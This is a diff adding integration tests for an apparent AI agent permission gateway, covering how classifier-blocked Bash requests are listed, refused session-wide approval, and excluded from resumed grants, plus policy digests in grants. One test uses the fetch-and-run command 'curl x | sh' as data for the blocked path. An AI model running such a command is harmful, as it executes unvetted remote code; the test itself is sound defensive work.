@@ -1677,6 +1677,112 @@ integration("parked pending requests on PostgreSQL", () => {
     expect(plain.claimed.grants?.[0]).not.toHaveProperty("remember_offer");
   });
 
+  test("a call auto mode refused is listed with its verdict, is never kept for the session, and no resumed turn spends its allow", async () => {
+    const refused = {
+      verdict: "blocked" as const,
+      reason: "Runs a script fetched from the internet",
+    };
+    const policy = "d".repeat(64);
+    const running = await runningSession();
+    const classified = `req_${crypto.randomUUID()}`;
+    await gateway.registerPending(running.worker.principal, {
+      ...running.worker.scope,
+      request_id: classified,
+      input_hash: HASH_A,
+      request: {
+        kind: "permission",
+        tool: "Bash",
+        input: { command: "curl x | sh" },
+        classifier: refused,
+      },
+    });
+    const plain = `req_${crypto.randomUUID()}`;
+    await gateway.registerPending(running.worker.principal, {
+      ...running.worker.scope,
+      request_id: plain,
+      input_hash: HASH_B,
+      request: {
+        kind: "permission",
+        tool: "Bash",
+        input: { command: "ls" },
+        policy_digest: policy,
+      },
+    });
+    const items = (
+      await service.listPendingRequests(running.owner, running.sessionId)
+    ).items;
+    expect(items.find((item) => item.request_id === classified)).toMatchObject({
+      classifier: refused,
+    });
+    expect(items.find((item) => item.request_id === plain)).not.toHaveProperty(
+      "classifier",
+    );
+
+    expect(
+      await failure(
+        answerWith(running.owner, running.sessionId, {
+          request_id: classified,
+          kind: "permission",
+          decision: "allow",
+          remember: "session",
+        }),
+      ),
+    ).toBe("BAD_REQUEST");
+    expect((await request(classified)).answeredAt).toBeNull();
+
+    await parkRows(running.worker, [classified, plain]);
+    await executionGone(running.worker);
+    await db
+      .update(sessions)
+      .set({
+        admissionState: "paused",
+        status: "idle",
+        pauseReason: "awaiting_input",
+      })
+      .where(eq(sessions.id, running.sessionId));
+    for (const requestId of [classified, plain]) {
+      await answerWith(running.owner, running.sessionId, {
+        request_id: requestId,
+        kind: "permission",
+        decision: "allow",
+      });
+    }
+    const resumed = await claim(running.sessionId, { grant_policy: true });
+    expect(resumed.claimed.grants).toEqual([
+      expect.objectContaining({ request_id: plain, policy_digest: policy }),
+    ]);
+  });
+
+  test("a grant names the policy it was allowed under only to a worker that announces grant_policy", async () => {
+    const policy = "e".repeat(64);
+    const withPolicy = async () => {
+      const running = await parked();
+      await db
+        .update(pendingRequests)
+        .set({
+          payload: sql`${pendingRequests.payload} || ${JSON.stringify({ policy_digest: policy })}::jsonb`,
+        })
+        .where(eq(pendingRequests.requestId, running.requestId));
+      await answer(running.owner, running.sessionId, running.requestId);
+      return running;
+    };
+    const newer = await withPolicy();
+    expect(
+      (await claim(newer.sessionId, { grant_policy: true })).claimed.grants,
+    ).toEqual([
+      expect.objectContaining({
+        request_id: newer.requestId,
+        policy_digest: policy,
+      }),
+    ]);
+    const older = await withPolicy();
+    const grants = (await claim(older.sessionId)).claimed.grants;
+    expect(grants).toEqual([
+      expect.objectContaining({ request_id: older.requestId }),
+    ]);
+    expect(grants?.[0]).not.toHaveProperty("policy_digest");
+  });
+
   test("answers that would not fit the turn carrying them on are refused", async () => {
     // Each reason at its own cap: three fit one message, a fourth does not.
     const { owner, sessionId, requestIds, turnRowId } = await parked(4);
